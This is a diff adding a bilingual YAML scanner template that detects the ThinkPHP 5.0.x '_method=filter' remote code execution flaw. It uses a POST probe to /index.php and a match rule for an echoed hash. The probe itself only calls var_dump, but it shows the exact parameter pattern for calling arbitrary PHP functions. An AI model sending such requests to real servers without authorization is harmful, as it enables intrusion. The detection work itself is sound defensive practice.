@@ -1,0 +1,67 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-tp-method-filter-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /index.php
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: c=var_dump&f=f7e0b956540676a129760a3eae309294&_method=filter
+    AdditionalParams: ''
+    Remark: _method=filter 触发框架对 c/f 参数的回调执行，回显 md5(2333)
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: f7e0b956540676a129760a3eae309294
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 88
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: ThinkPHP
+Lang:
+  - php
+Tags:
+  - rce
+  - thinkphp
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP _method=filter 任意函数调用（MD5 回显）
+    Description: |
+      ThinkPHP 5.0.x 的请求分发允许通过 _method=filter 指定回调函数（c 参数）处理输入
+      （f 参数），攻击者可调用任意 PHP 函数，造成远程代码执行。
+      判定依据（**强特征回显**）：c=var_dump&f=md5(2333)，漏洞实例响应体出现
+      string(32) "f7e0b956540676a129760a3eae309294"；该散列为本次探测的随机常数，
+      正常页面不会包含。
+      已知边界：与既有 _method=__construct 系列模板（全局池已覆盖）是不同入口，互为补充；
+      只做 var_dump 无害回显。
+    Solution: |
+      升级 ThinkPHP 至官方修复版本；拦截 _method 参数中的非白名单值。
+  en:
+    Name: ThinkPHP _method=filter Arbitrary Function Call (MD5 Echo)
+    Description: |
+      ThinkPHP 5.0.x request dispatching lets _method=filter pick a callback function
+      (parameter c) applied to attacker input (parameter f), enabling arbitrary PHP
+      function calls and RCE.
+      Detection (strong evidence): c=var_dump&f=md5(2333) makes a vulnerable instance echo
+      string(32) "f7e0b956540676a129760a3eae309294"; the hash is a probe constant that
+      normal pages never contain.
+      Known limits: a different entry point from the _method=__construct family already
+      covered by the global pool; harmless var_dump echo only.
+    Solution: |
+      Upgrade ThinkPHP to the patched version; reject non-whitelisted _method values.
